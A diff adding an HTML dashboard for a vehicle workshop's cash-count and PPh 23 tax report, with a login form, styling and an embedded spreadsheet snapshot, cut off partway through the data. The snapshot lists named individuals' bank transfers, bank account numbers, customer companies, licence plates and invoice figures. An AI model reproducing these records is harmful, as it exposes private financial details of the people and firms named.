@@ -1,0 +1,1604 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Cash Opname Bengkel</title>
+<meta property="og:type" content="website">
+<meta name="twitter:card" content="summary">
+<meta property="og:title" content="Cash Opname Bengkel">
+<meta property="og:site_name" content="Cash Opname Bengkel">
+<meta name="twitter:title" content="Cash Opname Bengkel">
+<meta name="color-scheme" content="only light">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,500;9..144,600&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@500;600&display=swap" rel="stylesheet">
+<meta name="claude:search" content="Laporan Berita Acara Cash Opname Bengkel (GR Adam Malik, GR Flamboyan, Body Repair, Otoxpert) dari Google Sheet, lengkap dengan rincian PPh 23, serah terima, laporan selisih, export PDF dan Excel.">
+<style>
+:root{--bg:#fff;--paper:#fff;--ink:#1b2430;--mut:#667085;--line:#cfd6df;--head:#1f4e78;--headink:#fff;--soft:#f3f6fa;--warn:#b42318;--warnbg:#fef3f2;--ok:#067647;--okbg:#ecfdf3;--amber:#b54708;--amberbg:#fffaeb}
+:root{color-scheme:light}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:14px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body class="locked">
+<style>
+.bar{position:sticky;top:0;z-index:5;background:var(--paper);border-bottom:1px solid var(--line);padding:10px 16px;display:flex;flex-wrap:wrap;gap:10px 16px;align-items:center}
+.bar h1{font-size:16px;margin:0;font-weight:700}
+.bar .sp{flex:1}
+.stamp{color:var(--mut);font-size:12px}
+.btn{border:1px solid var(--line);background:var(--paper);color:var(--ink);border-radius:8px;padding:7px 12px;font:inherit;font-size:13px;cursor:pointer}
+.btn:hover{background:var(--soft)}
+.btn.pri{background:var(--head);color:#fff;border-color:var(--head)}
+.tabs{display:flex;gap:6px;padding:12px 16px 0;flex-wrap:wrap}
+.tab{border:1px solid var(--line);border-bottom:none;background:var(--soft);color:var(--mut);padding:11px 20px;border-radius:12px 12px 0 0;font:inherit;font-size:15px;font-weight:600;cursor:pointer}
+.tab[aria-selected=true]{background:var(--paper);color:var(--ink)}
+.tab .dot{display:inline-block;width:8px;height:8px;border-radius:50%;margin-left:7px;background:var(--ok)}
+.tab .dot.bad{background:var(--warn)}
+main{padding:0 0 40px}
+.wrap{max-width:none;margin:0 auto}
+.alerts{margin:12px 0 0;display:grid;gap:8px}
+.alert{padding:10px 14px;border-radius:8px;border:1px solid;font-size:13px}
+.alert.err{background:var(--warnbg);color:var(--warn);border-color:var(--warn)}
+.alert.inf{background:var(--amberbg);color:var(--amber);border-color:var(--amber)}
+.alert.okk{background:var(--okbg);color:var(--ok);border-color:var(--ok)}
+</style>
+<style>
+:root{--serif:"Fraunces",Georgia,"Times New Roman",serif;--mono:"JetBrains Mono",ui-monospace,Menlo,Consolas,monospace;--blue:#2f6fed}
+body{font-family:"Inter",system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+.shell{max-width:1180px;margin:0 auto;padding:0 20px}
+.top{display:flex;flex-wrap:wrap;justify-content:space-between;align-items:flex-start;gap:12px 24px;padding:34px 0 18px;border-bottom:1px solid var(--line)}
+.top h1{font-family:var(--serif);font-weight:600;font-size:clamp(22px,3.2vw,32px);line-height:1.1;margin:0;letter-spacing:-.5px}
+.per{margin:6px 0 0;color:var(--mut);font-size:15px;white-space:pre-line;line-height:1.5}
+.ctl{display:flex;flex-direction:column;align-items:flex-end;gap:8px;min-width:0}
+.ctlrow{display:flex;flex-wrap:wrap;align-items:center;justify-content:flex-end;gap:12px}
+.live{display:flex;align-items:center;gap:10px;color:var(--mut);font-size:15px}
+.live b{color:var(--ink);font-weight:600}
+.lico{width:30px;height:30px;border-radius:8px;background:var(--ok);color:#fff;display:grid;place-items:center;flex:none}
+.lico.warn{background:#d97706}.lico.off{background:#dc2626}
+.lico svg{width:17px;height:17px}
+.rbtn{display:inline-flex;align-items:center;gap:10px;border:1px solid var(--line);background:var(--soft);color:var(--mut);border-radius:14px;padding:13px 22px;font:inherit;font-size:16px;font-weight:600;cursor:pointer}
+.rbtn:hover{background:var(--paper);color:var(--ink)}
+.rbtn:disabled{cursor:progress;opacity:.8}
+.rbtn svg{width:22px;height:22px;color:var(--blue)}
+body.loading .rbtn svg,body.loading .lico svg{animation:spin 1s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.src{color:var(--mut);font-size:15px;text-align:right}
+.hero{display:grid;grid-template-columns:minmax(0,1.35fr) minmax(0,1fr);gap:28px;margin:28px 0 8px}
+.big{border:1px solid var(--line);border-radius:20px;padding:34px 38px;background:linear-gradient(135deg,var(--soft),var(--paper))}
+.big .lbl{margin:0;color:var(--mut);font-size:16px}
+.big .num{font-family:var(--serif);font-weight:600;font-size:clamp(32px,4.8vw,58px);line-height:1.05;margin:18px 0 14px;letter-spacing:-1px;word-break:break-word}
+.big .sub{margin:0;color:var(--mut);font-size:16px}
+.big .sub b{color:var(--ink);font-family:var(--mono);font-weight:600;font-size:.92em}
+.tiles4{display:grid;grid-template-columns:1fr 1fr;gap:18px}
+.tl{border:1px solid var(--line);border-radius:14px;padding:16px 20px;background:var(--paper);min-width:0}
+.tl .h{display:flex;align-items:center;gap:9px;color:var(--mut);font-size:14px}
+.tl .d{width:10px;height:10px;border-radius:50%;flex:none}
+.tl .v{font-family:var(--mono);font-weight:600;font-size:clamp(16px,1.9vw,22px);margin:10px 0 6px;white-space:nowrap}
+.tl .s{color:var(--mut);font-size:13px}
+.tl.red{background:var(--warnbg);border-color:var(--warn)}
+.tl.red .v{color:var(--warn)}
+.tools{display:flex;flex-wrap:wrap;justify-content:space-between;align-items:flex-end;gap:10px;margin-top:22px}
+.tools .tabs{padding:0}
+.skel{color:var(--mut);padding:30px 0}
+.tabbar{border-bottom:1px solid var(--line);overflow:visible}
+.tabbar .tabs{padding:10px 0 0;gap:clamp(4px,1vw,8px);flex-wrap:nowrap;overflow:visible}
+.tabbar .tab,.sub .tab{flex:0 1 auto;min-width:0;border-top:3px solid transparent;margin-bottom:-1px;white-space:nowrap;border-bottom:1px solid var(--line);font-size:clamp(12px,1.5vw,15px);padding:clamp(8px,1.4vw,11px) clamp(8px,1.8vw,20px)}
+.tab .sm{display:none}
+.tabbar .tab[aria-selected=true],.sub .tab[aria-selected=true]{border-top-color:var(--blue);border-bottom-color:var(--paper)}
+.sub{padding:0!important;gap:clamp(4px,1vw,8px);flex-wrap:nowrap}
+.tools{align-items:flex-end;border-bottom:1px solid var(--line);margin-top:18px!important;padding-bottom:0}
+.tools>div:last-child{padding-bottom:8px}
+@media (max-width:640px){.sub{width:100%}.sub .tab{flex:1;text-align:center}}
+@media print{.sub{display:none!important}}
+.wrap .paper+.paper{margin-top:24px}
+
+.clk{cursor:pointer;transition:box-shadow .15s,transform .15s}
+.clk:hover{box-shadow:0 6px 20px rgba(16,24,40,.12);transform:translateY(-1px)}
+.clk:focus-visible{outline:2px solid var(--blue);outline-offset:2px}
+#modal[hidden]{display:none}
+#modal{position:fixed;inset:0;z-index:50;display:flex;align-items:center;justify-content:center;padding:16px}
+.mback{position:absolute;inset:0;background:rgba(15,23,42,.45)}
+.mbox{position:relative;background:#fff;color:#1b2430;border-radius:18px;width:min(1000px,100%);max-height:92vh;display:flex;flex-direction:column;box-shadow:0 20px 60px rgba(0,0,0,.3)}
+.mhead{display:flex;justify-content:space-between;gap:12px;padding:20px 24px 12px;border-bottom:1px solid var(--line)}
+.mhead h2{font-family:var(--serif);font-weight:600;font-size:clamp(19px,3vw,24px);margin:0}
+.mhead p{margin:4px 0 0;color:var(--mut);font-size:14px}
+.mclose{border:0;background:none;font-size:30px;line-height:1;cursor:pointer;color:var(--mut);padding:0 4px;align-self:flex-start}
+.mbody{padding:12px 24px;overflow:auto;flex:1}
+.mbody h3{font-size:16px;margin:14px 0 8px}
+.mbody .tw{overflow-x:auto}
+.mact{display:flex;justify-content:flex-end;gap:8px;padding:12px 24px 16px;border-top:1px solid var(--line)}
+body.mopen{overflow:hidden}
+body.viewer #mXls,body.viewer #mPdf{display:none}
+@media (max-width:640px){#modal{padding:0}.mbox{width:100%;max-height:100dvh;height:100dvh;border-radius:0}.mhead,.mbody,.mact{padding-left:14px;padding-right:14px}.mact .btn{flex:1}}
+@media print{body.pm .shell,body.pm #login,body.pm .mback,body.pm .mact,body.pm .mclose{display:none!important}body.pm #modal{position:static;display:block;padding:0}body.pm .mbox{box-shadow:none;max-height:none;width:100%;border-radius:0}body.pm .mbody{overflow:visible;padding:8px 0}body.pm .mhead{padding:0 0 8px}body.pm{overflow:visible}}
+.tools{margin-top:10px}
+@media (max-width:860px){.top{padding:22px 0 14px}.hero{gap:14px;margin-top:18px}.big{padding:24px 22px}.big .lbl,.big .sub{font-size:14px}.big .num{margin:12px 0 8px}.tiles4{gap:12px}.tl{padding:14px 16px}.tl .h{font-size:13px}.tl .v{font-size:clamp(15px,4vw,20px);margin:8px 0 4px}.tl .s{font-size:12px}.live{font-size:13px;align-items:flex-start}.rbtn{padding:10px 16px;font-size:14px;border-radius:12px}.rbtn svg{width:18px;height:18px}.src{font-size:13px}.per{font-size:13px}.ctl{width:100%}.tools{justify-content:stretch}.tools>div{margin-left:0!important;width:100%;flex-wrap:wrap}.tools .btn{flex:1}.paper{overflow-x:auto;padding-left:12px;padding-right:12px}}
+@media (max-width:520px){.shell{padding:0 12px}.tabbar .tab{padding:8px 7px;font-size:12px}.tab .lg{display:none}.tab .sm{display:inline}.tab .cnt{margin-left:4px;min-width:16px;padding:0 4px;font-size:11px;line-height:16px}.top h1{font-size:23px}.hero{grid-template-columns:1fr}.tl .v{font-size:clamp(15px,5vw,20px)}.big .num{font-size:clamp(30px,10vw,44px)}}
+@media (max-width:360px){.tabbar .tab{padding:8px 5px;font-size:11px}.tabbar .tabs{gap:3px}}
+@media print{.paper{break-after:page}.paper:last-child{break-after:auto}.tabbar{display:none!important}}
+@media (max-width:860px){.hero{grid-template-columns:1fr}.big{padding:28px}.ctl,.ctlrow{align-items:flex-start;justify-content:flex-start}.src{text-align:left}}
+@media print{.top,.hero,.tools{display:none!important}.shell{padding:0;max-width:none}}
+</style>
+<style>
+body.locked .shell{display:none}
+body:not(.locked) #login{display:none}
+#login{background:#fff!important;color:#111;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:24px;background:var(--paper)}
+.lg-box{width:min(100%,380px)}
+.lg-box h1{font-family:var(--serif);font-weight:600;font-size:clamp(22px,5vw,26px);text-align:center;margin:0 0 18px;letter-spacing:-.3px}
+.lg-in{position:relative;margin-bottom:11px}
+.lg-in input{width:100%;height:46px;border:1.5px solid var(--line);background:#e8f0fe;border-radius:13px;padding:0 44px;font:inherit;font-size:16px;text-align:center;color:#111;outline:none}
+.lg-in input:focus{border-color:#111;border-width:2.5px;background:#e8f0fe}
+.lg-eye{position:absolute;right:10px;top:50%;transform:translateY(-50%);border:0;background:none;cursor:pointer;color:#6b7280;padding:8px;display:grid;place-items:center}
+.lg-eye svg{width:22px;height:22px}
+.lg-btn{width:100%;height:46px;border:0;border-radius:13px;background:#2a4bd7;color:#fff;font:inherit;font-size:16px;font-weight:700;cursor:pointer}
+.lg-btn:hover{background:#2340bd}
+.lg-err{color:#dc2626;text-align:center;margin:10px 0 0;font-size:14px;min-height:20px}
+.who{color:var(--mut);font-size:14px;text-align:right}
+.who button{border:0;background:none;color:var(--blue);font:inherit;font-size:14px;cursor:pointer;padding:0;text-decoration:underline}
+body.viewer .xm,body.viewer #bSel{display:none}
+.xm{position:relative;display:inline-block}.xm .btn{white-space:nowrap}.xm .btn:after{content:' \25BE';font-size:11px}
+.xmenu{position:absolute;right:0;top:calc(100% + 6px);z-index:60;background:#fff;border:1px solid var(--line);border-radius:10px;box-shadow:0 8px 24px rgba(0,0,0,.14);min-width:250px;padding:6px}
+.xmenu[hidden]{display:none}
+.xmenu button{display:block;width:100%;text-align:left;border:0;background:none;font:inherit;padding:9px 12px;border-radius:8px;cursor:pointer;color:#111}
+.xmenu button:hover{background:var(--soft)}.xmenu b{display:block;font-size:14px}.xmenu small{display:block;color:var(--mut);font-size:12px;margin-top:2px}
+@media (max-width:860px){.tools .xm{flex:1}.tools .xm .btn{width:100%}.xmenu{min-width:min(280px,86vw)}}
+@media (max-width:860px){.who{text-align:left;font-size:13px}}
+@media print{#login,.who{display:none!important}body.viewer{display:none}}
+</style>
+<div id="login"><form class="lg-box" id="lgForm" autocomplete="off">
+<h1>Cash Opname</h1>
+<div class="lg-in"><input id="lgUser" type="text" placeholder="Nama pengguna" autocomplete="username" required></div>
+<div class="lg-in"><input id="lgPass" type="password" placeholder="Kata sandi" autocomplete="current-password" required><button class="lg-eye" id="lgEye" type="button" aria-label="Lihat kata sandi"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-7.5 11-7.5S23 12 23 12s-4 7.5-11 7.5S1 12 1 12z"/><circle cx="12" cy="12" r="3"/></svg></button></div>
+<button class="lg-btn" type="submit">Masuk</button>
+<p class="lg-err" id="lgErr" role="alert"></p>
+</form></div>
+<div class="shell">
+<nav class="tabbar noprint"><div class="tabs" id="tabs" role="tablist"></div></nav>
+<header class="top noprint">
+  <div>
+    <h1 id="ttl">Cash Opname</h1>
+    <p class="per" id="per">Per : -</p>
+  </div>
+  <div class="ctl">
+    <div class="ctlrow">
+      <div class="live"><span class="lico" id="lico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M20 11a8 8 0 0 0-14.5-4.5L4 8"/><path d="M4 4v4h4"/><path d="M4 13a8 8 0 0 0 14.5 4.5L20 16"/><path d="M20 20v-4h-4"/></svg></span><span id="stamp">Memuat data…</span></div>
+      <button class="rbtn" id="bReload" type="button"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12a9 9 0 0 1-15.5 6.2L3 16"/><path d="M3 21v-5h5"/><path d="M3 12a9 9 0 0 1 15.5-6.2L21 8"/><path d="M21 3v5h-5"/></svg><span id="rlabel">Refresh</span></button>
+    </div>
+    <div class="src" id="src">Sumber: -</div>
+  </div>
+</header>
+<section class="hero noprint" id="hero"></section>
+<div class="tools noprint">
+  <div class="tabs sub" id="seg" role="tablist"><button type="button" class="tab sg" data-s="ba" role="tab">Berita Acara</button><button type="button" class="tab sg" data-s="st" role="tab">Serah Terima</button><button type="button" class="tab sg" data-s="pph" role="tab">PPh 23</button><button type="button" class="tab sg" data-s="sel" role="tab">Selisih<span class="cnt" id="selCnt"></span></button></div>
+  <div style="display:flex;gap:8px;margin-left:auto"><span class="xm"><button class="btn" id="bXls" type="button" aria-haspopup="true">Export Excel</button><div class="xmenu" hidden></div></span><span class="xm"><button class="btn pri" id="bPrint" type="button" aria-haspopup="true">Export PDF</button><div class="xmenu" hidden></div></span></div>
+</div>
+<div class="alerts noprint" id="alerts"></div>
+<main><div class="wrap" id="view"></div></main>
+</div>
+
+<style>
+.paper{background:var(--paper);border:1px solid var(--line);border-radius:0 12px 12px 12px;padding:28px 30px;margin-top:0}
+.paper h2{text-align:center;margin:0 0 4px;font-size:18px;letter-spacing:.5px}
+.paper .sub{text-align:center;margin:0 0 18px;font-weight:600}
+table{border-collapse:collapse;width:100%}
+table.ba th,table.ba td{border:1px solid var(--line);padding:6px 8px}
+table.ba th{background:var(--head);color:var(--headink);font-weight:600;text-align:center}
+table.ba td.n{text-align:right;font-variant-numeric:tabular-nums;white-space:nowrap}
+table.ba td.c{text-align:center}
+table.ba tr.tot td{font-weight:700;background:var(--soft)}
+table.ba tr.sec td{border:none;font-weight:700;padding-top:14px;background:transparent}
+table.ba td.diff{font-weight:700;color:var(--warn);background:var(--warnbg)}
+.per{margin:8px 0 14px;color:var(--mut)}
+.notes{margin-top:6px}
+.notes td{border:none;padding:3px 6px;vertical-align:top}
+.notes td:first-child{width:34px;text-align:center}
+.notes th{border:none;text-align:left;padding:3px 6px}
+.notes td.warn{color:var(--warn)}
+.close{margin:22px 0 10px}
+.stform{display:flex;flex-wrap:wrap;gap:10px 14px;align-items:flex-end;background:#fff;border:1px solid var(--line);border-radius:12px;padding:12px 14px;margin:12px 0}
+.stform b{flex:0 0 100%;font-size:14px}
+.stf{display:flex;flex-direction:column;gap:4px;font-size:12.5px;color:var(--mut);flex:1 1 170px}
+.stf input{font:inherit;font-size:14px;color:var(--ink,#111);padding:8px 10px;border:1px solid var(--line);border-radius:8px;background:#fff}
+.pphq{width:100%;max-width:340px;margin:8px 0;padding:8px 10px;border:1px solid var(--line);border-radius:8px;font:inherit;font-size:14px;background:#fff}
+.chk{margin:4px 0;font-size:13px}.chk.ok{color:#067647}.chk.bad{color:#b42318}
+.stsw{display:flex;gap:8px;margin:12px 0 0}
+@media print{.stform,.stsw{display:none!important}}
+.sign{margin-top:8px}
+.sign td{border:none;text-align:center;vertical-align:bottom;padding:2px 6px}
+.sign .gh{font-weight:600;padding-bottom:62px}
+.sign .nm{font-weight:700;text-decoration:underline;padding-top:6px}
+.sign .rl{color:var(--mut);font-size:12.5px}
+.lamp{margin-top:26px}
+.tab .cnt{display:inline-block;min-width:20px;margin-left:7px;padding:0 6px;border-radius:10px;background:var(--amberbg);color:var(--amber);font-size:12px;line-height:20px;text-align:center}
+.tab .cnt.bad{background:var(--warnbg);color:var(--warn)}
+.tiles{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:10px;margin:0 0 18px}
+.tile{border:1px solid var(--line);border-radius:10px;padding:10px 12px;background:var(--soft)}
+.tile b{display:block;font-size:22px}.tile b.bad{color:var(--warn)}
+.tile span{color:var(--mut);font-size:12.5px}
+.sg{margin-top:18px}.sg h3{font-size:15px;margin:0 0 8px;border:none;padding:0}
+.okmsg{color:var(--ok);background:var(--okbg);padding:8px 12px;border-radius:8px;margin:0}
+table.sel td{vertical-align:top}
+table.sel ul{margin:0 0 4px;padding-left:18px}
+.chip{display:inline-block;padding:2px 9px;border-radius:12px;font-size:12px;font-weight:600;white-space:nowrap}
+.chip.cek{background:var(--warnbg);color:var(--warn)}.chip.transfer,.chip.perhatian{background:var(--amberbg);color:var(--amber)}.chip.jelas{background:#eff6ff;color:#1d4ed8}.chip.bulat{background:var(--soft);color:var(--mut);border:1px solid var(--line)}
+.lamp h3{font-size:15px;margin:0 0 10px;padding-top:14px;border-top:2px solid var(--head)}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(300px,1fr));gap:18px}
+table.mini th,table.mini td{border:1px solid var(--line);padding:5px 8px}
+table.mini th{background:var(--soft);text-align:left}
+table.mini td.n{text-align:right;font-variant-numeric:tabular-nums;white-space:nowrap}
+table.mini tr.tot td{font-weight:700;background:var(--soft)}
+.cap{font-weight:600;margin:0 0 6px}
+.mut{color:var(--mut)}
+@media (max-width:640px){.paper{padding:16px 12px;overflow-x:auto}table.ba{min-width:640px}}
+@media print{
+  @page{size:A4;margin:12mm}
+  body{background:#fff;color:#000}
+  .noprint{display:none!important}
+  main{padding:0}.wrap{max-width:none}
+  .paper{border:none;padding:0;border-radius:0}
+  table.ba th{background:#1f4e78!important;color:#fff!important;-webkit-print-color-adjust:exact;print-color-adjust:exact}
+  .lamp{break-before:page}
+  .sign,.notes tr{break-inside:avoid}
+}
+</style>
+
+<div id="modal" hidden><div class="mback" id="mBack"></div><div class="mbox" role="dialog" aria-modal="true" aria-labelledby="mTitle">
+<div class="mhead"><div><h2 id="mTitle"></h2><p id="mSub"></p></div><button class="mclose" id="mX" type="button" aria-label="Tutup">&times;</button></div>
+<div class="mbody" id="mBody"></div>
+<div class="mact"><button class="btn" id="mXls" type="button">Export Excel</button><button class="btn pri" id="mPdf" type="button">Export PDF</button></div>
+</div></div>
+<script type="application/json" id="snapshot">{"1774325705": [["PENGELUARAN KAS KECIL", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "PPh 23"], ["Pengeluaran yang belum dicatat", "", "", "PECAHAN KAS KECIL", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "GR Adam Malik"], ["Keterangan", "Jumlah", "", "Pecahan", "", "Lembar", "Total", "", "Tgl", "Sudah Setor Bank", "Ket Bank", "", "No", "Tgl", "Nama", "Jumlah (Rp)", "Keterangan", "Bank", "", "No", "NAMA", "NO.POLISI", "TGL INVOICE", "NO.INVOICE", "PPH23", "TGL LPK"], ["PPH 23", "Rp1.688.626", "", "Rp100.000", "x", "3", "Rp300.000", "", "24/11/2026", "Rp8.700.000", "Permata", "", "1", "19/11/2026", "Ripka Puspasari", "Rp100.000.000", "Transfer Belum Input", "BCA (0222309989)", "", "1", "ANAM KOTO", "BK 1343 IM", "03/09/2026", "0149/0926", "13.548", "06/10/2026"], ["Pisang & Bunga Datuk", "Rp42.000", "", "Rp50.000", "x", "175", "Rp8.750.000", "", "", "", "", "", "2", "20/11/2026", "Marliana Abbas", "Rp37.000.000", "Transfer Belum Input", "BCA (0222309989)", "", "Rp2", "ADHYA INDO JAYA", "BK 1374 AEH", "26/09/2026", "2160/0926", "15.723", "09/10/2026"], ["PPH 23 Kamindo Anugrah Perkasa", "Rp40.917", "", "Rp20.000", "x", "1", "Rp20.000", "", "", "", "", "", "3", "21/11/2026", "Masdiati", "Rp5.000.000", "Transfer Belum Input", "BCA (0222309989)", "", "Rp3", "BANK MAYAPADA", "BK 1258 QY", "02/12/2026", "0816/0226", "23.742", "09/03/2026"], ["Tagih Derek Flamboyan BK 8567 FP", "Rp300.000", "", "Rp10.000", "x", "17", "Rp170.000", "", "", "", "", "", "4", "23/11/2026", "-", "Rp3.000.000", "Transfer Belum Input", "BRI (005301005425305)", "", "Rp4", "BANK MAYAPADA", "BK 1797 OY", "21/09/2026", "1696/0926", "13.156", "08/10/2026"], ["Tagih Derek Gagak Hitam BK 8567 FP", "Rp300.000", "", "Rp5.000", "x", "64", "Rp320.000", "", "", "", "", "", "5", "24/11/2026", "Abdul Aziz Pilly", "Rp72.000.000", "Transfer Belum Input", "Mandiri (1050013541010)", "", "Rp5", "BANK MAYAPADA", "BK 1358 QV", "05/10/2026", "0251/1026", "2.970", "13/10/2026"], ["BBM BK 1411 JAS (M Nur Syahputra)", "Rp300.000", "", "Rp2.000", "x", "1", "Rp2.000", "", "", "", "", "", "6", "25/11/2026", "Rismawati Bulolo", "Rp5.000.000", "Transfer Belum Input", "BCA (0222309989)", "", "Rp6", "BANK MAYAPADA", "BK 1376 QB", "12/10/2026", "0779/1026", "24.325", "20/10/2026"], ["Gand Total", "Rp2.671.543", "", "Rp1.000", "x", "19", "Rp19.000", "", "", "", "", "", "7", "25/11/2026", "Sutanthy", "Rp10.000.000", "Transfer Belum Input", "BCA (0222309989)", "", "Rp7", "BANK MAYAPADA", "BK 1851 QS", "14/10/2026", "0998/1026", "3.665", "23/10/2026"], ["", "", "", "Rp500", "x", "41", "Rp20.500", "", "", "", "", "", "8", "25/11/2026", "Muhammad Azhar", "Rp5.000.000", "Transfer Belum Input", "BCA (0222309989)", "", "Rp8", "BANK MAYAPADA", "BK 1258 QY", "16/10/2026", "1203/1026", "24.501", "26/10/2026"], ["", "", "", "Rp200", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "Rp9", "BANK MAYAPADA", "BK 1883 GN", "30/10/2026", "2411/1026", "17.899", "17/11/2026"], ["", "", "", "Rp100", "x", "2", "Rp200", "", "", "", "", "", "", "", "", "", "", "", "", "Rp10", "BANK MESTIKA DHARMA", "BK 1338 BMD", "25/2/2026", "0766/0226", "33.522", "3/9/2026"], ["", "", "", "Total", "", "", "Rp9.601.700", "", "", "", "", "", "", "", "", "", "", "", "", "Rp11", "BANK MESTIKA DHARMA", "BK 1388 BMF", "25/02/2026", "0830/0226", "8.658", "03/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp12", "BANK MESTIKA DHARMA", "BK 1338 BMD", "25/02/2026", "0945/0226", "13.438", "03/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp13", "BANK INDONESIA", "BK 58 I", "02/10/2026", "0122/1026", "59.548", "17/11/2026"], ["", "", "", "PECAHAN SALDO KAS BESAR (KASIR)", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp14", "BANK INDONESIA", "BK 1671 L", "19/10/2026", "1488/1026", "6.960", "17/11/2026"], ["", "", "", "Pecahan", "", "Lembar", "Total", "", "", "", "", "", "", "", "", "", "", "", "", "Rp15", "GARDA BHAKTI NUSANTARA", "BK 1163 ABF", "25/7/2026", "1599/0726", "33.245", "3/9/2026"], ["", "", "", "Rp100.000", "x", "1", "Rp100.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp16", "GARDA BHAKTI NUSANTARA", "BK 1864 AEU", "07/10/2026", "0376/1026", "6.361", "21/10/2026"], ["", "", "", "Rp50.000", "x", "10", "Rp500.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp17", "GARDA BHAKTI NUSANTARA", "BK 1163 ABF", "15/10/2026", "1114/1026", "7.911", "28/10/2026"], ["", "", "", "Rp20.000", "x", "2", "Rp40.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp18", "GARDA BHAKTI NUSANTARA", "BK 1770 KU", "30/10/2026", "2421/1026", "16.910", "16/11/2026"], ["", "", "", "Rp10.000", "x", "8", "Rp80.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp19", "GAYO MINERAL RESOURCES", "B 1658 DOY", "22/5/2026", "1612/0526", "40.896", "22/5/2026"], ["", "", "", "Rp5.000", "x", "35", "Rp175.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp20", "GAYO MINERAL RESOURCES", "B 1658 DOY", "20/08/2026", "1429/0826", "5.606", "20/08/2026"], ["", "", "", "Rp2.000", "x", "39", "Rp78.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp21", "GAYO MINERAL RESOURCES", "B 9577 SBK", "31/08/2026", "2298/0826", "24.570", "31/08/2026"], ["", "", "", "Rp1.000", "x", "23", "Rp23.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp22", "GAYO MINERAL RESOURCES", "B 9466 SBK", "21/10/2026", "1656/1026", "31.246", "22/10/2026"], ["", "", "", "Rp500", "x", "8", "Rp4.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp23", "HERFIN JAYA", "BK 1813 ADS", "17/9/2026", "1335/0926", "24.269", "1/10/2026"], ["", "", "", "Rp200", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "Rp24", "KOGELAHAR INDONUSA", "BK 7 JT", "30/09/2026", "2412/0926", "33.411", "15/10/2026"], ["", "", "", "Rp100", "x", "0", "Rp0", "", "", "", "", "", "", "", "", "", "", "", "", "Rp25", "KARYA AGUNG SAWITA", "BB 8221 KB", "27/08/2026", "1975/0826", "29.043", "1/10/2026"], ["", "", "", "Subtotal", "", "", "Rp1.000.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp26", "KARYA AGUNG SAWITA", "BK 1258 ABC", "07/09/2026", "0542/0926", "26.513", "08/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp27", "KARYA AGUNG SAWITA", "BB 8031 KB", "21/09/2026", "1666/0926", "30.888", "13/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp28", "MITRA MEDIKA SUMUTINDO", "BK 1766 TX", "03/10/2026", "0146/1026", "18.331", "3/10/2026"], ["", "", "", "PECAHAN KAS BESAR", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Rp29", "MITRA MEDIKA SUMUTINDO", "BK 1766 TX", "12/10/2026", "0788/1026", "47.619", "12/10/2026"], ["", "", "", "Pecahan", "", "Lembar", "Total", "", "", "", "", "", "", "", "", "", "", "", "", "Rp30", "MITRA MEDIKA SUMUTINDO", "BK 1401 AAE", "13/10/2026", "0960/1026", "22.832", "15/10/2026"], ["", "", "", "Rp100.000", "x", "233", "Rp23.300.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp31", "MITRA MEDIKA SUMUTINDO", "BK 1766 TX", "15/10/2026", "1084/1026", "9.702", "15/10/2026"], ["", "", "", "Rp50.000", "x", "45", "Rp2.250.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp32", "MADINA AGROLESTARI", "BB 9334 RA", "3/9/2026", "0214/0926", "44.344", "26/10/2026"], ["", "", "", "Rp20.000", "x", "1", "Rp20.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp33", "MEDAN TROPICAL CANNING", "BK 1012 AEM", "29/10/2026", "2345/1026", "16.206", "7/11/2026"], ["", "", "", "Rp10.000", "x", "2", "Rp20.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp34", "SEIRAMA LAJU", "B 1650 PYL", "14/7/2026", "0695/0726", "26.000", "03/09/2026"], ["", "", "", "Rp5.000", "x", "1", "Rp5.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp35", "SEIRAMA LAJU", "B 1075 PIJ", "14/09/2026", "1149/0926", "2.376", "01/10/2026"], ["", "", "", "Rp2.000", "x", "3", "Rp6.000", "", "", "", "", "", "", "", "", "", "", "", "", "Rp36", "SEIRAMA LAJU", "", "", "", "20.517"], ["", "", "", "Rp1.000", "x", "1", 